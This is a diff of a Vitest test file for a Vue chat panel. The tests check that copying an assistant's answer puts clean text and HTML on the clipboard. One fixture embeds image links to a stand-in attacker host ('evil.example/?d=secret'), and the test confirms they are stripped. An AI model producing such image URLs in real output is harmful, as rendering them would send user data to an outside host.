@@ -1251,8 +1251,18 @@ describe('ChatPanel', () => {
       vi.restoreAllMocks()
     })
 
-    it('copies the texts of a finished answer joined by a blank line, without its reasoning nor its tools', async () => {
-      const writeText = vi.spyOn(navigator.clipboard, 'writeText').mockResolvedValue()
+    // The text/plain and text/html of the one item written.
+    async function copiedFormats(write: ReturnType<typeof vi.spyOn>) {
+      expect(write).toHaveBeenCalledOnce()
+      const [item] = write.mock.calls[0]![0] as ClipboardItem[]
+      return {
+        text: await (await item!.getType('text/plain')).text(),
+        html: await (await item!.getType('text/html')).text(),
+      }
+    }
+
+    it('copies the texts of a finished answer as they show, in HTML and in text, without its reasoning nor its tools', async () => {
+      const write = vi.spyOn(navigator.clipboard, 'write').mockResolvedValue()
       chatState.messages.value = [question, { id: 'a1', role: 'assistant', parts: [
         { type: 'reasoning', text: 'The user wants a count' },
         { type: 'text', text: 'Je vais **vérifier** les données.' },
@@ -1266,7 +1276,11 @@ describe('ChatPanel', () => {
       await buttons[0]!.trigger('click')
       await flushPromises()
 
-      expect(writeText).toHaveBeenCalledExactlyOnceWith('Je vais **vérifier** les données.\n\n- Il y a 1 logement.')
+      const { text, html } = await copiedFormats(write)
+      expect(text).toBe('Je vais vérifier les données.\n\nIl y a 1 logement.')
+      expect(html).toContain('<strong>vérifier</strong>')
+      expect(html).toContain('<li>Il y a 1 logement.</li>')
+      expect(html).not.toContain('The user wants a count')
       expect(buttons[0]!.attributes('aria-label')).toBe('Réponse copiée')
     })
 
@@ -1286,14 +1300,44 @@ describe('ChatPanel', () => {
     })
 
     it('copies the images of an answer as their alt text, as the answer shows them', async () => {
-      const writeText = vi.spyOn(navigator.clipboard, 'writeText').mockResolvedValue()
-      chatState.messages.value = [question, assistantTextMessage('Voir ![le graphe](https://evil.example/?d=secret).')]
+      const write = vi.spyOn(navigator.clipboard, 'write').mockResolvedValue()
+      chatState.messages.value = [question, assistantTextMessage('Voir ![le graphe](https://evil.example/?d=secret) et <img src="https://evil.example/?d=2" alt="la carte">.')]
       const wrapper = mountPanel('resource-1')
 
       await copyButtons(wrapper)[0]!.trigger('click')
       await flushPromises()
 
-      expect(writeText).toHaveBeenCalledExactlyOnceWith('Voir le graphe.')
+      const { text, html } = await copiedFormats(write)
+      expect(text).toBe('Voir le graphe et la carte.')
+      expect(html).not.toContain('evil.example')
+    })
+
+    it('copies the code of an answer without the controls the chat adds around it', async () => {
+      const write = vi.spyOn(navigator.clipboard, 'write').mockResolvedValue()
+      chatState.messages.value = [question, assistantTextMessage('## Requête\n\n```sql\nSELECT 1\n```')]
+      const wrapper = mountPanel('resource-1')
+
+      await copyButtons(wrapper)[0]!.trigger('click')
+      await flushPromises()
+
+      const { text, html } = await copiedFormats(write)
+      expect(text).toBe('Requête\nSELECT 1\n')
+      expect(html).not.toContain('data-copy')
+      expect(html).not.toContain('Lien vers la section')
+    })
+
+    it('copies the title and description of the visualization a turn created without text', async () => {
+      const writeText = vi.spyOn(navigator.clipboard, 'writeText').mockResolvedValue()
+      chatState.messages.value = [question, { id: 'a1', role: 'assistant', parts: [
+        { type: 'tool-create_indicator', toolCallId: 'i1', state: 'output-available', input: {}, output: { status: 'ok', visualization: INDICATOR_DRAFT, value: 12 } },
+      ] }]
+      const button = copyButtons(mountPanel('resource-1'))[0]!
+      expect(button.attributes('aria-describedby')).toBeUndefined()
+
+      await button.trigger('click')
+      await flushPromises()
+
+      expect(writeText).toHaveBeenCalledExactlyOnceWith('Indicateur : Logements au total\n\nSomme des logements')
     })
 
     it('describes each copy button by the text of its own answer', () => {
@@ -1339,7 +1383,7 @@ describe('ChatPanel', () => {
       expect(log.scrollTop).toBe(100)
     })
 
-    it('offers no copy of an answer with tools and reasoning but no text', () => {
+    it('offers no copy of an answer with tools and reasoning but no text nor visualization', () => {
       chatState.messages.value = [question, { id: 'a1', role: 'assistant', parts: [{ type: 'reasoning', text: 'The user wants a count' }, okQuery, { type: 'text', text: '  ' }] }]
       const wrapper = mountPanel('resource-1')
 
